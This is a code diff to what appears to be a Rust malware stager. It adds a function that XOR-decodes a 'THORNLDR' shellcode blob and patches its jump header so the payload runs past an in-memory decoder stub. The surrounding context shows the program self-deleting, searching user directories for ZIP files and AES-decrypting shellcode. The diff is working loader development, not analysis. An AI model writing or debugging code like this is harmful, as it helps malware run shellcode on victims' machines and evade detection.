@@ -22,6 +22,42 @@ fn self_delete() {
     }
 }
 
+/// Decode a THORNLDR blob that contains a per-build XOR decoder stub.
+///
+/// The builder XOR-encrypts the stub+PE region (blob[56..pe_offset+pe_size])
+/// and places a 40-byte in-shellcode decoder at blob[16..56].  That decoder
+/// would modify the memory region in-place at runtime, but the region has
+/// already been set to PAGE_EXECUTE_READ before the thread starts — writing
+/// to it causes an immediate access violation.
+///
+/// Instead we decrypt here in the stager's own RW memory, then patch the
+/// header JMP (byte 1) from 0x0E (→ decoder at blob[16]) to 0x36 (→ stub
+/// directly at blob[56]), so the thread bypasses the now-irrelevant decoder.
+///
+/// Blobs without the XOR header (byte 0 != 0xEB or byte 1 != 0x0E) are
+/// returned as-is for backwards compatibility.
+fn decode_blob(encrypted: &[u8]) -> Vec<u8> {
+    if encrypted.len() < 56 || encrypted[0] != 0xEB || encrypted[1] != 0x0E {
+        return encrypted.to_vec();
+    }
+    // XOR key lives at decoder offset 29 = blob offset 45.
+    let xor_key   = encrypted[45];
+    let pe_offset = u32::from_le_bytes(encrypted[8..12].try_into().unwrap_or([0; 4])) as usize;
+    let pe_size   = u32::from_le_bytes(encrypted[12..16].try_into().unwrap_or([0; 4])) as usize;
+    let decode_end = pe_offset.saturating_add(pe_size);
+
+    let mut blob = encrypted.to_vec();
+    if decode_end <= blob.len() {
+        for b in &mut blob[56..decode_end] {
+            *b ^= xor_key;
+        }
+    }
+    // JMP rel8 from offset 0: target = 2 + displacement.
+    // 56 - 2 = 54 = 0x36  →  jumps directly to stub, skipping decoder.
+    blob[1] = 0x36;
+    blob
+}
+
 fn main() {
     // Collect candidate ZIP paths from common user directories
     let mut search_dirs: Vec<std::path::PathBuf> = Vec::new();
@@ -65,7 +101,7 @@ fn main() {
     let shellcode = match Aes256CbcDec::new(key.into(), iv.into())
         .decrypt_padded_mut::<Pkcs7>(&mut dec_buf)
     {
-        Ok(sc)  => sc.to_vec(),
+        Ok(sc)  => decode_blob(sc),
         Err(_)  => return,
     };
 
